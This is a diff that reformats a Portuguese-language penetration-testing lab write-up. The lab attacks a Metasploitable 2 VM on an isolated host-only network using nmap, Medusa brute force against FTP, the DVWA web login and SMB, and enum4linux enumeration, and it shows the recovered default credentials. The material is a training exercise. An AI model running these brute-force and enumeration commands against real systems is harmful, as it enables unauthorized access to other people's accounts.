@@ -1,61 +1,69 @@
-1. > Instalar e configurar duas máquinas virtuais, uma com Kali Linux para poder realizar os testes e a outra com Metaxploit 2 para servir de laboratório, sendo as duas máquinas em rede Host-Only para evitar exposição a redes externas. Por segurança, salvar uma snapshots das máquinas antes da execução para restaurar o laboratório limpo. Salvar um snapshot das duas máquinas para ter um ponto de reversão. Ao fim checar a conexão realizando um ping para o ip do Metasploitable.
+# Configuração do Ambiente
+1. Instalar e configurar duas máquinas virtuais, uma com Kali Linux para poder realizar os testes e a outra com Metaxploit 2 para servir de laboratório, sendo as duas máquinas em rede Host-Only para evitar exposição a redes externas. Por segurança, salvar uma snapshots das máquinas antes da execução para restaurar o laboratório limpo. Salvar um snapshot das duas máquinas para ter um ponto de reversão. Ao fim checar a conexão realizando um ping para o ip do Metasploitable.
 
     ```bash
     ping -c 3 192.168.56.101
     ```
 
-2. > Mapear as portas que estão abertas no Metaxploit:
+2. Mapear as portas que estão abertas no Metaxploit:
 
     ```bash
     nmap -sV -p 21,22,80,445,139 192.168.56.101
     ```
 
 # Força bruta em FTP
-1. > Utilizar o medusa em conjunto com users.txt e pass.txt para tentar fazer um ataque de força bruta:
+1. Utilizar o medusa em conjunto com users.txt e pass.txt para tentar fazer um ataque de força bruta:
  
     ```bash
     medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
     ```
 
-2. > Resultado:
+2. Resultado:
 
     ```bash
     2026-12-19 05:30:20 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
     ```
-    
-3. > Com a credencial em mãos utilizar as credenciais do usuário msfadmin e senha msfadmin para acessar o FTP:
+
+3. Com a credencial em mãos utilizar as credenciais do usuário msfadmin e senha msfadmin para acessar o FTP:
 
     ```bash
     ftp 192.168.56.101
-
+    
     Name (192.168.56.101:kali): msfadmin
     331 Please specify the password.
     Password: msfadmin
     230 Login successful.
     ```
 # Formulário Web (DVWA)
-1. > Agora, utilizando o endereço http://192.168.56.101/dvwa/login.php como próximo laboratório e analisando as requisições e os campos de login:
+1. Agora, utilizando o endereço http://192.168.56.101/dvwa/login.php como próximo laboratório e analisando as requisições e os campos de login:
 
+    ```bash
     medusa -h 192.168.56.101 -U users.txt -P pass.txt -M http \
     -m PAGE: '/dvwa/login.php' \
     -m FORM: 'username=^USER^password=^PASS^&Login=login' \
     -m 'FAIL=Login failed' -t 6
+    ```
 
 
-2. > Resultado de destaque:
+2. Resultado de destaque:
 
+    ```bash
     2026-12-19 06:00:25 ACCOUNT CHECK: [http] Host: 192.168.56.101 (1 of 1, 0 complete) User: admin (3 of 4, 5 complete) Password: password (2 of 4 complete)
     2026-12-19 06:00:25 ACCOUNT FOUND: [http] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
+    ```
 
-3. > Agora com a informação das contas existentes o acesso da página é liberado.
+3. Agora com a informação das contas existentes o acesso da página é liberado.
 
 # SMB
-1. > Fazendo a numeração com o seguinte comando:
+1. Fazendo a numeração com o seguinte comando:
 
+    ```bash
     enum4linux -a 192.168.56.101 | tee enum4_output.txt     
+    ```
 
-2. > Resultado de destaque:
+2. Resultado de destaque:
 
+    ```bash
     user:[games] rid:[0x3f2]
     user:[nobody] rid:[0x1f5]
     user:[bind] rid:[0x4ba]
@@ -84,16 +92,19 @@
     user:[sys] rid:[0x3ee]
     user:[klog] rid:[0x4b6]
     user:[postfix] rid:[0x4bc]
+    ```
 
 
     medusa -h 192.168.56.101 -U usersSMB.txt -P passSMB.txt -M smbnt -t smbnt -t 2 -T 50 
 
-3. > Resultado de destaque:
+3. Resultado de destaque:
 
     2026-12-19 06:06:40 ACCOUNT CHECK: [smbnt] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 5, 1 complete) Password: msfadmin (4 of 5 complete)
     2026-12-19 06:06:40 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
 
-4. > Agora confirmando o acesso da invasão:
+4. Agora confirmando o acesso da invasão:
+
+    ```bash
     smbclient -L //192.168.56.101 -U msfadmin                               
     Password for [WORKGROUP\msfadmin]: msfadmin
 
@@ -113,3 +124,4 @@
         Workgroup            Master
         ---------            -------
         WORKGROUP            METASPLOITABLE
+        ```
